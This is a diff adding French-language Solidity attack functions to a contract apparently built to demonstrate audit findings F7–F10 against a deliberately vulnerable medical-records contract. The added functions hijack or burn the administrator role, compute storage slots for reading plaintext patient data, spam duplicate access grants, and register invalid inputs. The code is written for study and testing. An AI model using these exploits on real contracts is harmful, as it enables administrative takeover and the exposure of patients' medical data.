@@ -154,6 +154,107 @@ contract MedSecure_Attaquant {
         _appel(abi.encodeWithSignature("modifierVerification(address,bool)", compte, statut));
         emit AttaqueReussie("F6", "Statut de verification modifie");
     }
+        // =====================================================================
+    //  F7 — Prise de contrôle de l'administration (lignes 116-118)
+    // =====================================================================
 
+    /// @notice F7 (a) — L'attaquant se nomme administrateur du système.
+    function attaqueF7_PrendreAdministration() external seulementOperateur {
+        if (cibleSecurisee) {
+            // Version sécurisée : transfert en deux étapes (proposer puis accepter)
+            _appel(abi.encodeWithSignature("proposerAdministration(address)", address(this)));
+            _appel(abi.encodeWithSignature("accepterAdministration()"));
+        } else {
+            _appel(abi.encodeWithSignature("transfererAdministration(address)", address(this)));
+        }
+        emit AttaqueReussie("F7", "Administration detournee");
+    }
+
+    /// @notice F7 (b) — Rend le système définitivement sans administrateur (address(0)).
+    function attaqueF7_BruleAdministration() external seulementOperateur {
+        if (cibleSecurisee) {
+            _appel(abi.encodeWithSignature("proposerAdministration(address)", address(0)));
+        } else {
+            _appel(abi.encodeWithSignature("transfererAdministration(address)", address(0)));
+        }
+        emit AttaqueReussie("F7", "Administration envoyee vers address(0)");
+    }
+
+    // =====================================================================
+    //  F8 — Données médicales stockées en clair on-chain (lignes 11, 25, 41, 93)
+    // =====================================================================
+
+    /// @notice F8 — Calcule l'emplacement de stockage EXACT du champ contenu d'un document.
+    /// @dev    Cette attaque est HORS-CHAÎNE : il suffit d'appeler eth_getStorageAt(cible, slot)
+    ///         sur n'importe quel nœud RPC (ou de décoder les calldata de la transaction
+    ///         ajouterDocument). Même si lireDocuments était protégé, le contenu resterait
+    ///         lisible. Disposition du stockage de MedSecure_vulnerable :
+    ///           slot 0 = administrateur, slot 1 = acteurs, slot 2 = dossiers
+    ///           base = keccak256(patient . 2)
+    ///           base+0 nomPatient | base+1 proprietaire | base+2 documents.length
+    ///           base+3 accesAutorise | base+4 listeAutorisations.length
+    ///           documents[i] = keccak256(base+2) + 4*i  (titre, contenu, auteur, dateAjout)
+    function calculerSlotContenu(address patient, uint256 index) public pure returns (bytes32) {
+        uint256 base = uint256(keccak256(abi.encode(patient, uint256(2))));
+        uint256 debutTableau = uint256(keccak256(abi.encode(base + 2)));
+        return bytes32(debutTableau + 4 * index + 1);
+    }
+
+    /// @notice F8 — Slot du nom du patient (stocké en clair).
+    function calculerSlotNomPatient(address patient) public pure returns (bytes32) {
+        return keccak256(abi.encode(patient, uint256(2)));
+    }
+
+    /// @notice F5/F9 — Slot de accesAutorise[professionnel] (survit au delete du dossier).
+    function calculerSlotAcces(address patient, address professionnel) public pure returns (bytes32) {
+        uint256 base = uint256(keccak256(abi.encode(patient, uint256(2))));
+        return keccak256(abi.encode(professionnel, base + 3));
+    }
+
+    /// @notice F9 — Slot de listeAutorisations.length.
+    function calculerSlotLongueurAutorisations(address patient) public pure returns (bytes32) {
+        uint256 base = uint256(keccak256(abi.encode(patient, uint256(2))));
+        return bytes32(base + 4);
+    }
+
+    // =====================================================================
+    //  F9 — Gestion incohérente des autorisations / absence d'historique
+    //       (lignes 69-74, 76-81, 83-87, 104-106)
+    // =====================================================================
+
+    /// @notice F9 (a) — Accorde n fois l'accès à une adresse quelconque (non enregistrée,
+    ///         non vérifiée) sans même posséder de dossier : aucune vérification, doublons
+    ///         illimités dans listeAutorisations (croissance non bornée = gas griefing),
+    ///         et des événements AccesAccorde trompeurs pour les indexeurs hors-chaîne.
+    function attaqueF9_AutorisationsIncoherentes(address beneficiaire, uint256 n) external seulementOperateur {
+        for (uint256 i = 0; i < n; i++) {
+            _appel(abi.encodeWithSignature("accorderAcces(address)", beneficiaire));
+        }
+        emit AttaqueReussie("F9", "Autorisations dupliquees vers un acteur non verifie");
+    }
+
+    /// @notice F9 (b) — Consultation d'un dossier : aucune trace n'est conservée
+    ///         (fonction view, aucun événement, aucune écriture en stockage).
+    function attaqueF9_ConsultationSansTrace(address patient) external view returns (uint256 nbDocuments) {
+        (bool ok, bytes memory ret) = cible.staticcall(abi.encodeWithSignature("lireDocuments(address)", patient));
+        if (!ok) {
+            assembly {
+                revert(add(ret, 32), mload(ret))
+            }
+        }
+        if (!cibleSecurisee) {
+            nbDocuments = abi.decode(ret, (MedSecure.Document[])).length;
+        }
+    }
+
+    // =====================================================================
+    //  F10 — Validation des entrées absente
+    // =====================================================================
+
+    /// @notice F10 — Enregistre address(0) avec un nom vide et le rôle « Aucun » : accepté.
+    function attaqueF10_EntreesInvalides() external seulementOperateur {
+        _appel(abi.encodeWithSignature("enregistrerActeur(address,string,uint8)", address(0), "", uint8(0)));
+        emit AttaqueReussie("F10", "Entrees invalides acceptees");
+    }
 }
 
